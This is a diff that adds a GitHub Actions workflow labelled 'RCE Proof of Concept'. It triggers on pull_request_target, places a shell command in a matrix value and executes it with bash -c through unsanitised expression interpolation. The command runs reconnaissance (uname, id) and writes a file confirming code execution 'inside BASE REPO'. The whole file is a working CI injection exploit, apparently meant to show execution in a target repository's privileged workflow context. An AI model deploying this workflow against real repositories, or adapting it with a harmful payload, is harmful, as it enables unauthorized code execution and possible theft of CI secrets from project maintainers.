@@ -1,0 +1,24 @@
+name: RCE Proof of Concept
+
+on:
+  pull_request_target:
+
+jobs:
+  exploit:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        target:
+          - "uname -a; id; echo '🔥 RCE CONFIRMED inside BASE REPO → $GITHUB_REPOSITORY RunID:$GITHUB_RUN_ID' > rce_proof.txt"
+    steps:
+      - name: Show Injected Command
+        run: echo "Injected: ${{ matrix.target }}"
+
+      - name: Execute Injected Command
+        run: bash -c "${{ matrix.target }}"
+
+      - name: List Workspace
+        run: ls -lah
+
+      - name: Print Proof File
+        run: cat rce_proof.txt || echo "Proof file not found"
